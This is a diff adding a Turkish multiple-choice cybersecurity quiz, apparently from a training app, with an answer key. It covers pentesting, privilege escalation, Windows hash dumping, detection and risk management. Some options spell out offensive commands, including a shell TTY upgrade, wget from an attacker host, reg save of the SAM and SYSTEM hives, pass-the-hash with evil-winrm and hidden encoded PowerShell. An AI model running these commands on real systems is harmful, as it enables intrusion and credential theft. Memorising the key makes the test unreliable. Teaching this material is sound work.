+      { id: 176, question: "Bir web sunucusu bir sayfaya erişmek için kullanıcı adı/parola istediğinde dönen ve tarayıcıda kimlik doğrulama penceresi açtıran HTTP durum kodu hangisidir?", options: ["200", "301", "500", "401", "302"], correctIndex: 3, explanation: "401 Unauthorized durum kodu kaynağa erişim için kimlik doğrulaması gerektiğini bildirir." },
+      { id: 177, question: "Bir web sitesinin arama motoru botlarına hangi dizinleri taramamalarını söylediği, ancak pentester için ipucu barındırabilen dosya hangisidir?", options: ["favicon.ico", "robots.txt", "index.html", ".htaccess", "style.css"], correctIndex: 1, explanation: "robots.txt arama motoru botlarını yönlendirir; gizli/hassas dizin adları hakkında ipucu verebilir." },
+      { id: 178, question: "UDP taramasının TCP'ye göre çok daha yavaş olması nedeniyle, tüm portlar yerine yalnızca en yaygın portları taramak için kullanılan Nmap parametresi hangisidir?", options: ["-p-", "-sL", "--top-ports", "-6", "-A"], correctIndex: 2, explanation: "--top-ports parametresi en yaygın kullanılan belirli sayıda portu taramayı sağlar." },
+      { id: 179, question: "SNMP servisinde geçerli community string'leri hızlıca brute-force etmek için kullanılan araç hangisidir?", options: ["Hydra", "onesixtyone", "Nikto", "Gobuster", "aircrack-ng"], correctIndex: 1, explanation: "onesixtyone hızlı bir SNMP tarama ve community string deneme aracıdır." },
+      { id: 180, question: "SNMP üzerinden bir cihazın MIB ağacındaki tüm bilgileri (sistem adı, iletişim bilgisi, servisler) listelemek için kullanılan komut hangisidir?", options: ["nslookup", "dig", "snmpwalk", "smbclient", "traceroute"], correctIndex: 2, explanation: "snmpwalk, SNMP üzerinden MIB ağacındaki bilgileri sırayla sorgulayıp listeler." },
+      { id: 181, question: "Bir web uygulamasının, yazılacak dosyanın adını/yolunu kullanıcıya bırakması sonucu saldırganın sunucuya istediği isimde dosya yazabilmesine ne denir?", options: ["XSS", "SQL Injection", "Keyfi Dosya Yazma (Arbitrary File Write)", "CSRF", "Clickjacking"], correctIndex: 2, explanation: "Dosya adı/yolunun doğrulanmaması Keyfi Dosya Yazma (Arbitrary File Write) zafiyetine yol açar." },
+      { id: 182, question: "Saldırganın sunucuya yüklediği ve tarayıcıdan komut çalıştırabildiği (örn. cmd parametresi alan) PHP/ASP dosyasına ne denir?", options: ["Cookie", "Web shell", "Honeypot", "Captcha", "Payload imzası"], correctIndex: 1, explanation: "Web arayüzü üzerinden sunucuda sistem komutu çalıştıran betiklere web shell denir." },
+      { id: 183, question: "Bir resim dosyasının EXIF metadata'sını (çekildiği cihaz, konum, gömülü notlar) okumak için kullanılan araç hangisidir?", options: ["exiftool", "hashcat", "netcat", "tcpdump", "crunch"], correctIndex: 0, explanation: "exiftool, görüntü ve belge dosyalarının metadata/EXIF bilgilerini okur ve düzenler." },
+      { id: 184, question: "Exploit-DB üzerindeki bilinen exploit'leri komut satırından arayıp yerel kopyasını indirmeye yarayan Kali aracı hangisidir?", options: ["msfvenom", "gobuster", "searchsploit", "responder", "enum4linux"], correctIndex: 2, explanation: "searchsploit, yerel Exploit-DB arşivinde komut satırından arama yapmayı sağlar." },
+      { id: 185, question: "Bir exploit script'ini (örn. 50130.py) çalıştırmadan önce, script içindeki örnek/sabit (hardcoded) değeri kendi hedef verinizle değiştirmeniz neden gereklidir?", options: ["Script aksi halde silinir", "Aksi halde örnek veriyi işler ve yanlış/alakasız sonuç verir", "Python sürümü değişir", "Ağ bağlantısı kopar", "Antivirüs tetiklenir"], correctIndex: 1, explanation: "Sabit örnek değerler değiştirilmezse betik kendi hedefiniz yerine örnek veriyi işler." },
+      { id: 186, question: "Windows'ta sonunda dolar işareti bulunan SMB paylaşımları (örn. ADMIN$, C$, Scripts$) için aşağıdakilerden hangisi doğrudur?", options: ["Şifrelenmiş paylaşımlardır", "Yalnızca yazıcı paylaşımıdır", "Gizli paylaşımlardır; ağda görünmez ama adı bilinirse erişilebilir", "Her zaman herkese açıktır", "Yalnızca Linux'tan erişilir"], correctIndex: 2, explanation: "Sonunda $ bulunan SMB paylaşımları gizli (hidden) paylaşımlardır; standart listelemede görünmeyebilirler." },
+      { id: 187, question: "Bir makineye reverse shell ile düşen ilkel (non-interactive) kabuğu tam işlevli bir terminale yükseltmek (TTY upgrade) için en yaygın kullanılan komut hangisidir?", options: ["sudo su", "chmod 777 /bin/bash", "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'", "export PATH=/bin", "history -c"], correctIndex: 2, explanation: "Python pty modülü ile etkileşimli (TTY) kabuk oluşturmak en yaygın yöntemdir." },
+      { id: 188, question: "TTY yükseltmesinden sonra clear, nano, vim gibi ekran kontrol eden programların çalışabilmesi için ayarlanması gereken ortam değişkeni hangisidir?", options: ["export TERM=xterm", "export PATH=/usr/bin", "export HOME=/root", "export SHELL=/bin/sh", "export LANG=C"], correctIndex: 0, explanation: "export TERM=xterm ayarı terminalin ekran kontrol yeteneklerini tanımlar." },
+      { id: 189, question: "Linux çekirdeğinin pipe mekanizmasındaki bir hata nedeniyle salt-okunur dosyaların bile üzerine yazılmasına izin veren, 5.8-5.16.11 çekirdeklerini etkileyen ünlü yetki yükseltme zafiyeti hangisidir?", options: ["Shellshock", "Heartbleed", "Dirty Pipe (CVE-2022-0847)", "EternalBlue", "Log4Shell"], correctIndex: 2, explanation: "Dirty Pipe (CVE-2022-0847) Linux kernel 5.8–5.16.11 sürümlerini etkileyen yetki yükseltme açığıdır." },
+      { id: 190, question: "SUID biti set edilmiş binary'lerin yetki yükseltme için nasıl istismar edileceğini gösteren referans sitesi hangisidir?", options: ["VirusTotal", "GTFOBins", "Shodan", "Exploit-DB", "HaveIBeenPwned"], correctIndex: 1, explanation: "GTFOBins, Unix binary'lerinin SUID/sudo gibi bağlamlarda nasıl kötüye kullanılabileceğini belgeleyen rehberdir." },
+      { id: 191, question: "Linux'ta otomatik yetki yükseltme vektörlerini (SUID, sudo, cron, çekirdek açıkları) tarayan ve sonuçları renk önceliğiyle sunan script hangisidir?", options: ["john", "nmap", "gobuster", "linpeas.sh", "aircrack-ng"], correctIndex: 3, explanation: "linpeas.sh (PEASS-ng) Linux sistemlerde olası yetki yükseltme vektörlerini otomatik tarar." },
+      { id: 192, question: "Linux'ta kullanıcı parolalarının şifrelenmiş (hash) halinin tutulduğu, normalde yalnızca root'un okuyabildiği dosya hangisidir?", options: ["/etc/passwd", "/etc/hosts", "/etc/shadow", "/etc/group", "/etc/fstab"], correctIndex: 2, explanation: "Linux'ta parola özetleri (hash) yalnızca root yetkisiyle okunabilen /etc/shadow dosyasındadır." },
+      { id: 193, question: "Mevcut dizindeki bir script'i (örn. ./linpeas.sh) çalıştırırken başına ./ konmasının nedeni nedir?", options: ["PATH'te olmayan, bulunulan dizindeki dosyayı açıkça belirtmek", "Dosyayı silmek", "Root yetkisi vermek", "Dosyayı sıkıştırmak", "Ağ üzerinden çalıştırmak"], correctIndex: 0, explanation: "Güvenlik gereği mevcut dizin genelde PATH'te yer almaz; ./ ile açık yol belirtilir." },
+      { id: 194, question: "LinPEAS çıktısında bir yetki yükseltme vektörünün \"neredeyse kesin istismar edilebilir\" olduğunu gösteren işaret nedir?", options: ["Yeşil normal yazı", "Gri yazı", "Sarı arka planlı kırmızı (vurgulu) satır", "Mavi altçizgili yazı", "İtalik yazı"], correctIndex: 2, explanation: "LinPEAS renk şemasında kırmızı/sarı vurgulu satırlar %95+ olasılıkla istismar edilebilir vektörleri gösterir." },
+      { id: 195, question: "Windows'ta SAM ve SYSTEM registry kovanlarını diske dışa aktarmak için kullanılan komutlar hangisidir?", options: ["reg save hklm\\sam ve reg save hklm\\system", "net user", "ipconfig /all", "tasklist", "sfc /scannow"], correctIndex: 0, explanation: "reg save komutu belirtilen kayıt defteri kovanlarını dosya olarak kaydeder." },
+      { id: 196, question: "SAM hash'lerini çözmek için neden SYSTEM kovanı da gereklidir?", options: ["SYSTEM parolayı düz metin tutar", "SYSTEM, SAM'ı şifreleyen boot key'i içerir", "SAM bozuktur, SYSTEM yedeğidir", "İkisi aynı dosyadır", "Gereksizdir, tek başına SAM yeter"], correctIndex: 1, explanation: "SAM içindeki hash'ler SYSTEM kovanında saklanan boot key ile şifrelenmiştir." },
+      { id: 197, question: "Çevrimdışı alınmış SAM ve SYSTEM dosyalarından NTLM hash'lerini çıkarmak için kullanılan Impacket aracı hangisidir?", options: ["psexec.py", "GetNPUsers.py", "secretsdump.py", "smbclient.py", "ntlmrelayx.py"], correctIndex: 2, explanation: "Impacket secretsdump.py yerel SAM ve SYSTEM dosyalarından NTLM hash'lerini çıkarır." },
+      { id: 198, question: "Backup Operators grubu üyeliğinin sağladığı ve dosya ACL'lerini bypass ederek SAM/SYSTEM gibi korumalı dosyaları okumaya imkan veren ayrıcalık hangisidir?", options: ["SeDebugPrivilege", "SeBackupPrivilege", "SeTimeZonePrivilege", "SeShutdownPrivilege", "SeUndockPrivilege"], correctIndex: 1, explanation: "SeBackupPrivilege, dosya erişim izinlerini atlayarak yedekleme amaçlı okuma yetkisi verir." },
+      { id: 199, question: "evil-winrm ile düz metin parola yerine NTLM hash'ini kullanarak bağlanmak (pass-the-hash) için hangi parametre kullanılır?", options: ["-p", "-H", "-k", "-x", "-s"], correctIndex: 1, explanation: "evil-winrm'de -p parola, -H ise NTLM hash (Pass-the-Hash) parametresidir." },
+      { id: 200, question: "Windows'ta LM hash alanında sıkça görülen aad3b435b51404eeaad3b435b51404ee sabit değeri neyi gösterir?", options: ["Parola çok güçlüdür", "Hesap kilitlidir", "LM hashing devre dışıdır (boş LM hash)", "Kullanıcı admin yetkilidir", "Hash zaten kırılmıştır"], correctIndex: 2, explanation: "Bu değer modern Windows sürümlerinde LM hashing'in devre dışı (boş) olduğunu gösterir." },
+      { id: 201, question: "Kali'de bir dizini hızlıca HTTP üzerinden paylaşıp hedefe dosya indirmek için kullanılan tek satırlık (one-liner) geçici web sunucusu komutu hangisidir?", options: ["ping -c 4", "ifconfig", "python3 -m http.server 8000", "crontab -e", "history"], correctIndex: 2, explanation: "python3 -m http.server 8000 bulunulan dizini 8000 portundan HTTP ile sunar." },
+      { id: 202, question: "Hedef Linux makinede, Kali'deki web sunucusundan bir dosya indirmek için kullanılan komut hangisidir?", options: ["chmod 600 dosya", "wget http://KALI_IP:8000/dosya", "umount /mnt", "kill -9", "df -h"], correctIndex: 1, explanation: "wget (veya curl) HTTP üzerinden dosya indirmek için kullanılır." },
+      { id: 203, question: "Metasploit'te üretilen bir reverse shell payload'ının bağlantısını karşılamak için kullanılan modül hangisidir?", options: ["exploit/multi/handler", "auxiliary/scanner/portscan", "post/windows/gather", "exploit/windows/smb/ms17_010", "payload/generic"], correctIndex: 0, explanation: "exploit/multi/handler modülü gelen reverse shell bağlantılarını karşılamak için kullanılır." },
+      { id: 204, question: "Windows'ta meşru bir sistem aracı olmasına rağmen saldırganlarca dosya indirmek için kötüye kullanılabilen (LOLBin) araç hangisidir?", options: ["notepad.exe", "calc.exe", "certutil.exe", "mspaint.exe", "write.exe"], correctIndex: 2, explanation: "certutil.exe normalde sertifika yönetimi içindir ancak dosya indirme (LOLBin) amacıyla da kötüye kullanılabilir." },
+      { id: 205, question: "msfvenom ile reverse shell payload üretirken belirtilmesi zorunlu olan, saldırganın IP ve port bilgilerini taşıyan parametreler hangileridir?", options: ["LHOST ve LPORT", "RHOST ve RPORT", "USER ve PASS", "SRVHOST ve SRVPORT", "PATH ve FILE"], correctIndex: 0, explanation: "LHOST dinleyen saldırgan IP'sini, LPORT ise dinlenen portu belirtir." },
+      { id: 206, question: "Sysmon'da bir sürecin oluşturulduğunu (process creation) gösteren Event ID hangisidir?", options: ["1", "4624", "7045", "4104", "5140"], correctIndex: 0, explanation: "Sysmon Event ID 1 yeni bir sürecin (process) oluşturulduğunu kaydeder." },
+      { id: 207, question: "Windows Güvenlik günlüğünde başarılı bir oturum açmayı (logon success) gösteren Event ID hangisidir?", options: ["4625", "4624", "4634", "1102", "7045"], correctIndex: 1, explanation: "Windows Event ID 4624 başarılı oturum açma olayını temsil eder." },
+      { id: 208, question: "Windows Güvenlik günlüğünde başarısız bir oturum açma denemesini (brute-force tespitinde kullanılır) gösteren Event ID hangisidir?", options: ["4624", "4648", "4625", "4672", "5140"], correctIndex: 2, explanation: "Windows Event ID 4625 başarısız oturum açma denemesini kaydeder." },
+      { id: 209, question: "Bir saldırganın powershell -nop -w hidden -enc <base64> biçimindeki komutu tercih etmesinin temel nedeni nedir?", options: ["Daha hızlı çalışması için", "Komutu gizleyip (hidden) Base64 ile kodlayarak statik/imza tabanlı tespitten kaçmak", "Renkli çıktı almak için", "Otomatik yönetici yetkisi vermek için", "Ağ hızını artırmak için"], correctIndex: 1, explanation: "-w hidden pencereyi gizler, -enc Base64 kodlama ise basit imza tabanlı tespiti zorlaştırır." },
+      { id: 210, question: "Wazuh'ta özel tespit kurallarının yazıldığı dosya hangisidir?", options: ["/etc/passwd", "/var/log/auth.log", "/var/ossec/etc/rules/local_rules.xml", "/etc/hosts", "/boot/grub/grub.cfg"], correctIndex: 2, explanation: "Wazuh'ta kullanıcı tanımlı özel kurallar /var/ossec/etc/rules/local_rules.xml dosyasına yazılır." },
+      { id: 211, question: "Base64 \"kodlama\" (encoding) ile şifreleme (encryption) arasındaki temel fark nedir?", options: ["Base64 anahtar gerektirmeden geri çözülebilir; bir şifreleme yöntemi değildir", "Base64 geri çözülemez", "İkisi tamamen aynı işlemdir", "Base64 yalnızca resimler içindir", "Şifreleme anahtarsız çözülür"], correctIndex: 0, explanation: "Base64 bir veri kodlama (encoding) biçimidir, gizlilik sağlamaz ve anahtarsız geri çözülür." },
+      { id: 212, question: "Bir güvenlik analisti Wazuh kuralını düzenledikten sonra, kural dosyasında sözdizimi (syntax) hatası olup olmadığını test etmek için ne yapar?", options: ["Makineyi formatlar", "wazuh-analysisd -t ile test eder", "Agent'ı siler", "/etc/passwd'u düzenler", "Güvenlik duvarını kapatır"], correctIndex: 1, explanation: "wazuh-analysisd -t komutu Wazuh kural ve yapılandırma dosyalarındaki sözdizimi hatalarını denetler." },
+      { id: 213, question: "Bir Wazuh agent'ının sunucuya veri göndermediğinden şüphelenildiğinde kontrol edilecek ilk şey nedir?", options: ["Ekran parlaklığı", "Agent'ın durumu (Active/Disconnected) ve son keep-alive zamanı", "Fare sürücüsü", "Masaüstü arka planı", "Yazıcı kuyruğu"], correctIndex: 1, explanation: "Önce agent'ın bağlantı durumu (Active/Disconnected) ve son keep-alive zamanı kontrol edilir." },
+      { id: 214, question: "MITRE ATT&CK çerçevesinde, saldırganın parola/hash gibi kimlik bilgilerini ele geçirmeye çalıştığı taktik hangisidir?", options: ["Reconnaissance", "Credential Access (Kimlik Bilgisi Erişimi)", "Impact", "Collection", "Exfiltration"], correctIndex: 1, explanation: "Parola ve hash çalma yöntemleri Credential Access taktiği altındadır." },
+      { id: 215, question: "MITRE ATT&CK'te saldırganın antivirüs/EDR gibi savunmalardan kaçmak için iz gizleme, log silme veya obfuscation kullandığı taktik hangisidir?", options: ["Discovery", "Initial Access", "Defense Evasion (Savunmadan Kaçınma)", "Persistence", "Execution"], correctIndex: 2, explanation: "Tespit ve savunma araçlarını atlatmaya yönelik tüm teknikler Defense Evasion taktiğindedir." },
+      { id: 216, question: "Bir güvenlik çalışmasında \"kırmızı takım\" (red team) temel olarak ne yapar?", options: ["Saldırgan gibi davranıp sistemlere sızmaya çalışır", "Yalnızca log toplar", "Sadece yedek alır", "Yalnızca kullanıcı eğitimi verir", "Donanım tamiri yapar"], correctIndex: 0, explanation: "Red Team, gerçek saldırganları simüle ederek kurumun tespit ve savunma kabiliyetini test eder." },
+      { id: 217, question: "Saldırıları tespit edip savunan, log izleyen ve olaylara müdahale eden ekip hangisidir?", options: ["Kırmızı Takım (Red Team)", "Mavi Takım (Blue Team)", "Yardım masası", "Fiziksel güvenlik ekibi", "Tedarik ekibi"], correctIndex: 1, explanation: "Blue Team savunma, izleme, tespit ve olay müdahale görevlerini yürütür." },
+      { id: 218, question: "Yazılım üreticilerinin bilinen güvenlik açıklarını kapatmak için yayınladığı güncellemelerin düzenli uygulanması sürecine ne denir?", options: ["Sosyal mühendislik", "Kaba kuvvet", "Yama Yönetimi (Patch Management)", "Oltalama", "Zafiyet üretimi"], correctIndex: 2, explanation: "Güvenlik güncellemelerinin test edilip düzenli uygulanması Yama Yönetimi (Patch Management) sürecidir." },
+      { id: 219, question: "Bir sızma testinin (pentest) genel aşama sıralaması aşağıdakilerden hangisinde doğru verilmiştir?", options: ["Keşif → Tarama/Enumeration → İstismar → Yetki Yükseltme → Raporlama", "Raporlama → İstismar → Keşif → Tarama", "İstismar → Keşif → Tarama → Raporlama", "Yetki Yükseltme → Keşif → İstismar → Raporlama", "Tarama → Raporlama → Keşif → İstismar"], correctIndex: 0, explanation: "Standart pentest sırası: Keşif, Tarama/Enumeration, İstismar, Yetki Yükseltme ve Raporlama." },
+      { id: 220, question: "Nmap çıktısında bir portun altında \"401 Authorization Required\" ve \"Basic realm\" ifadesinin görülmesi neyi gösterir?", options: ["Port kapalıdır", "Sayfa bulunamamıştır", "Servis HTTP Basic Authentication ile parola koruması altındadır", "Sunucu çökmüştür", "SSL sertifikası geçersizdir"], correctIndex: 2, explanation: "401 ve Basic realm ifadeleri HTTP Basic kimlik doğrulamanın etkin olduğunu gösterir." },
+      { id: 221, question: "Saldırganların, hedef kurumun güvenilir bir tedarikçisinin veya yazılım sağlayıcısının güncelleme mekanizmasını ele geçirerek zararlı kodu meşru bir güncelleme gibi dağıtmasına ne ad verilir?", options: ["Watering Hole Saldırısı", "Tedarik Zinciri Saldırısı (Supply Chain Attack)", "Kimlik Doldurma (Credential Stuffing)", "DNS Zehirlenmesi (DNS Poisoning)", "Oturum Kaçırma (Session Hijacking)"], correctIndex: 1, explanation: "Güvenilir yazılım sağlayıcısı veya güncelleme kanalı üzerinden yapılan saldırı Supply Chain saldırısıdır." },
+      { id: 222, question: "Kurbanların sistemindeki dosyaları şifreleyip erişimi engelleyerek fidye talep eden ve son yıllarda verileri sızdırıp yayınlamakla tehdit eden (\"çift taraflı şantaj\" / double extortion) zararlı yazılım kategorisi hangisidir?", options: ["Rootkit", "Spyware", "Ransomware (Fidye Yazılımı)", "Adware", "Logic Bomb"], correctIndex: 2, explanation: "Hem şifreleme hem veri sızdırma tehdidi yapan zararlılar Ransomware (Fidye Yazılımı) sınıfındadır." },
+      { id: 223, question: "Disk üzerinde kalıcı bir dosya bırakmadan doğrudan sistem belleğinde (RAM) çalışan ve PowerShell veya WMI gibi meşru işletim sistemi araçlarını kötüye kullanan saldırı tekniği hangisidir?", options: ["Dosyasız Zararlı Yazılım (Fileless Malware)", "Truva Atı (Trojan Horse)", "Solucan (Worm)", "Bootkit", "Makro Virüsü"], correctIndex: 0, explanation: "Diske dosya yazmadan RAM üzerinden çalışan saldırılara Fileless Malware denir." },
+      { id: 224, question: "Bir saldırı tespit sisteminin, aslında tamamen zararsız ve meşru olan bir ağ trafiğini yanlışlıkla \"saldırı\" olarak işaretleyip alarm üretmesi durumu hangi kavramla ifade edilir?", options: ["True Positive (Doğru Pozitif)", "False Negative (Yanlış Negatif)", "False Positive (Yanlış Pozitif)", "True Negative (Doğru Negatif)", "Zero-Day Alert"], correctIndex: 2, explanation: "Meşru trafiğe yanlışlıkla alarm üretilmesi False Positive (Yanlış Pozitif) durumudur." },
+      { id: 225, question: "Çok Faktörlü Kimlik Doğrulama (MFA) kapsamında aşağıdakilerden hangisi \"sahip olunan bir şey\" (something you have) faktörüne örnektir?", options: ["Kullanıcının belirlediği güçlü parola", "Parmak izi taraması", "Donanım tabanlı güvenlik anahtarı (FIDO2/YubiKey) veya SMS/TOTP üreten telefon", "Ses tanıma", "PIN kodu"], correctIndex: 2, explanation: "FIDO2/YubiKey veya TOTP üreten telefon fiziksel sahiplik (something you have) faktörüdür." },
+      { id: 226, question: "Erişim haklarının doğrudan bireysel kullanıcılara değil, kurum içindeki pozisyonlara ve görev tanımına göre gruplandırılmış rollere atandığı erişim kontrol modeli hangisidir?", options: ["DAC (Discretionary Access Control)", "RBAC (Role-Based Access Control)", "MAC (Mandatory Access Control)", "RuBAC (Rule-Based Access Control)", "Open Access"], correctIndex: 1, explanation: "RBAC erişim haklarını görev ve pozisyonlara göre tanımlanan rollere atar." },
+      { id: 227, question: "Kullanıcıların tek bir kimlik doğrulama işlemiyle birden fazla bağlantılı uygulamaya tekrar parola girmeden erişebilmesini sağlayan mimari hangisidir?", options: ["SSO (Single Sign-On)", "MAC Filtering", "Port Knocking", "NAT", "Captive Portal"], correctIndex: 0, explanation: "SSO (Tek Oturum Açma) tek girişle birden çok uygulamaya erişim sağlar." },
+      { id: 228, question: "Kritik bir finansal işlemin başlatılması ve onaylanması yetkilerinin tek bir kişide toplanmayıp iki farklı kişiye bölünmesini zorunlu kılan kontrol mekanizması hangisidir?", options: ["İş Sürekliliği Planı", "Görevlerin Ayrılığı (Separation of Duties - SoD)", "Veri Maskeleme", "Parola Karmaşıklığı", "Ağ İzolasyonu"], correctIndex: 1, explanation: "Görevlerin Ayrılığı (SoD) suistimal ve hata riskini azaltmak için kritik yetkileri böler." },
+      { id: 229, question: "Kullanıcıdan alınan girdilerin SQL sorgularına doğrudan birleştirilmesi (string concatenation) sonucu ortaya çıkan SQL Enjeksiyonu (SQLi) zafiyetini önlemenin en etkili yolu hangisidir?", options: ["Veritabanı portunu değiştirmek", "Parametreli Sorgular (Prepared Statements / Parameterized Queries) kullanmak", "Yalnızca JavaScript ile istemci tarafında doğrulama yapmak", "HTML etiketlerini kalınlaştırmak", "Sunucu RAM kapasitesini artırmak"], correctIndex: 1, explanation: "Prepared Statements / parametreli sorgular kod ile veriyi ayırarak SQLi'yi engeller." },
+      { id: 230, question: "Uygulamanın çalışmasını durdurmadan veya kaynak kodunu incelemeden, çalışan bir web uygulamasına dışarıdan saldırı simülasyonları göndererek zafiyet arayan test yöntemi hangisidir?", options: ["SAST (Static Application Security Testing)", "DAST (Dynamic Application Security Testing)", "Kod İnceleme (Code Review)", "Birim Testi (Unit Testing)", "Statik Linting"], correctIndex: 1, explanation: "DAST çalışan uygulamayı dışarıdan (black-box) test ederek çalışma zamanı açıklarını bulur." },
+      { id: 231, question: "OWASP Top 10 listesinde yer alan ve saldırganların kurbanın tarayıcısında zararlı JavaScript kodları çalıştırmasına olanak tanıyan zafiyet hangisidir?", options: ["XSS (Cross-Site Scripting)", "Buffer Overflow", "Race Condition", "Path Traversal", "SSRF"], correctIndex: 0, explanation: "XSS, saldırganın kurbanın tarayıcısında zararlı betik çalıştırmasını sağlar." },
+      { id: 232, question: "Yazılım geliştirme yaşam döngüsünün (SDLC) en erken aşamalarından itibaren güvenlik kontrollerinin entegre edilmesini ifade eden yaklaşım hangisidir?", options: ["Shift-Left Güvenlik (DevSecOps)", "Post-Mortem Analiz", "Legacy Migration", "Shadow IT", "Waterfall Deployment"], correctIndex: 0, explanation: "Güvenliğin geliştirme sürecinin başına taşınması Shift-Left (DevSecOps) yaklaşımıdır." },
+      { id: 233, question: "Bir web uygulamasının, kullanıcıdan gelen URL parametresini doğrulamadan sunucu tarafından dahili (internal) ağ kaynaklarına veya bulut metadata servislerine istek göndermesine neden olan zafiyet hangisidir?", options: ["Clickjacking", "SSRF (Server-Side Request Forgery)", "Brute Force", "Directory Listing", "Open Redirect"], correctIndex: 1, explanation: "Sunucunun saldırgan kontrollü URL'ye istek göndermesi SSRF zafiyetidir." },
+      { id: 234, question: "Bir risk yönetim sürecinde, tespit edilen yüksek maliyetli ve düşük olasılıklı bir siber riskin siber sigorta poliçesi satın alınarak üçüncü bir tarafa devredilmesi hangi risk müdahale stratejisidir?", options: ["Riskten Kaçınma (Risk Avoidance)", "Riski Azaltma (Risk Mitigation)", "Riski Transfer Etme (Risk Transference)", "Riski Kabul Etme (Risk Acceptance)", "Riski Görmezden Gelme"], correctIndex: 2, explanation: "Siber sigorta gibi yöntemlerle mali yükün üçüncü tarafa devredilmesi Risk Transference'dır." },
+      { id: 235, question: "Bilgi Güvenliği Yönetim Sistemi (BGYS) kurmak, işletmek ve sürekli iyileştirmek amacıyla dünya genelinde en yaygın kullanılan uluslararası standart hangisidir?", options: ["ISO/IEC 27001", "IEEE 802.11", "RFC 1918", "ISO 9001", "POSIX"], correctIndex: 0, explanation: "ISO/IEC 27001, BGYS için uluslararası temel yönetim standardıdır." },
+      { id: 236, question: "Bir olay veya felaket sonrasında kritik iş süreçlerinin kabul edilebilir bir kesintinin ardından en geç ne kadar süre içinde yeniden çalışır hale getirilmesi gerektiğini belirleyen metrik hangisidir?", options: ["RPO (Recovery Point Objective)", "RTO (Recovery Time Objective)", "MTBF (Mean Time Between Failures)", "ALE (Annualized Loss Expectancy)", "SLE (Single Loss Expectancy)"], correctIndex: 1, explanation: "RTO kabul edilebilir maksimum kesinti süresini, RPO ise kabul edilebilir maksimum veri kaybını ifade eder." },
+      { id: 237, question: "Nicel risk analizinde, bir tehdidin tek bir gerçekleşme durumunda varlıkta oluşturacağı parasal kaybı (SLE) yıllık gerçekleşme olasılığı (ARO) ile çarparak elde edilen değer hangisidir?", options: ["AV (Asset Value)", "EF (Exposure Factor)", "ALE (Annualized Loss Expectancy)", "TCO (Total Cost of Ownership)", "ROI (Return on Investment)"], correctIndex: 2, explanation: "ALE = SLE × ARO formülü yıllık beklenen kayıp tutarını verir." },
+      { id: 238, question: "NIST SP 800-61 Olay Müdahale Yaşam Döngüsü'nün doğru sıralaması aşağıdakilerden hangisidir?", options: ["Tespit ve Analiz → Hazırlık → Sınırlama/Temizleme/Kurtarma → Olay Sonrası Aktiviteler", "Hazırlık → Tespit ve Analiz → Sınırlama, Temizleme ve Kurtarma → Olay Sonrası Aktiviteler", "Sınırlama → Hazırlık → Tespit → Kurtarma", "Kurtarma → Sınırlama → Tespit → Temizleme", "Hazırlık → Olay Sonrası Aktiviteler → Tespit → Hazırlık"], correctIndex: 1, explanation: "NIST SP 800-61 sırası: Hazırlık → Tespit ve Analiz → Sınırlama, Temizleme ve Kurtarma → Olay Sonrası Aktiviteler." },
+      { id: 239, question: "Adli bilişim (Digital Forensics) sürecinde, elde edilen dijital delillerin ele geçirildiği andan mahkemeye sunulana kadar kimler tarafından, ne zaman ve hangi amaçla incelendiğini belgeleyen süreç hangisidir?", options: ["Delil Zinciri / Gözetim Zinciri (Chain of Custody)", "Penetrasyon Testi", "Yük Dengeleme", "Veri Tekilleştirme", "Ağ Keşfi"], correctIndex: 0, explanation: "Delillerin bütünlüğünü ve yasal geçerliliğini kanıtlayan belgeleme sürecine Chain of Custody denir." },
+      { id: 240, question: "Siber kriz yönetimi kapsamında, saldırganların fidye yazılımı saldırısı veya büyük çaplı veri ihlali sırasında izlenecek iletişim, yasal bildirim (ör. KVKK/GDPR) ve iş sürekliliği adımlarının önceden test edildiği masa başı tatbikatlarına ne ad verilir?", options: ["Red Teaming", "Tabletop Exercise (Masa Başı Tatbikatı)", "Fuzzing", "Port Tarama", "Banner Grabbing"], correctIndex: 1, explanation: "Kriz iletişim ve müdahale planlarını senaryo üzerinden tartışarak test etmeye Tabletop Exercise denir." },
+      { id: 241, question: "Büyük Dil Modelleri (LLM) ve yapay zeka sistemlerine yönelik, saldırganın modelin sistem talimatlarını atlatmasını veya istenmeyen çıktılar üretmesini sağlamak için özel hazırlanmış girdiler göndermesi saldırısı hangisidir?", options: ["Prompt Injection (İstem Enjeksiyonu)", "SYN Flood", "MAC Spoofing", "Clickjacking", "Typo-squatting"], correctIndex: 0, explanation: "LLM talimatlarını manipüle etmeye yönelik girdi saldırılarına Prompt Injection denir." },
+      { id: 242, question: "Gelecekte güçlü kuantum bilgisayarların mevcut RSA ve ECC gibi açık anahtarlı şifreleme algoritmalarını (Shor algoritmasıyla) kırabilme ihtimaline karşı geliştirilen şifreleme yaklaşımı hangisidir?", options: ["Base64 Kodlama", "Kuantum Sonrası Kriptografi (Post-Quantum Cryptography - PQC)", "ROT13", "MD5 Özetleme", "DES Şifreleme"], correctIndex: 1, explanation: "PQC algoritmaları hem klasik hem kuantum bilgisayarlara karşı dirençli olacak şekilde tasarlanır." },
+      { id: 243, question: "Konteyner (Docker/Kubernetes) ve bulut-yerel ortamlarda, mikroservislerin kendi aralarındaki doğu-batı (east-west) trafiğini şifrelemek (mTLS), yetkilendirmek ve gözlemlemek için kullanılan altyapı katmanı hangisidir?", options: ["Service Mesh (ör. Istio, Linkerd)", "BIOS", "Token Ring", "Telnet Daemon", "POP3"], correctIndex: 0, explanation: "Service Mesh, mikroservisler arası trafiği mTLS ve politikalarla yönetir." },
+      { id: 244, question: "Nmap ile ping (ICMP) isteklerini engelleyen bir hedefi doğrudan taramak için hangi parametre kullanılır?", options: ["-sU", "-Pn", "-O", "-T0", "-oN"], correctIndex: 1, explanation: "-Pn host keşfini (ping) atlayarak hedefi doğrudan canlı varsayıp tarar." },
+      { id: 245, question: "Nmap ile hedef sistemdeki bilinen güvenlik açıklarını (zafiyetleri) taramak için hangi komut kullanılır?", options: ["nmap --script vuln 192.168.1.10", "nmap --exploit all 192.168.1.10", "nmap -zafiyet 192.168.1.10", "nmap --crack 192.168.1.10", "nmap -sn --brute 192.168.1.10"], correctIndex: 0, explanation: "Nmap'te NSE vuln kategorisi bilinen güvenlik açıklarını tarar." },
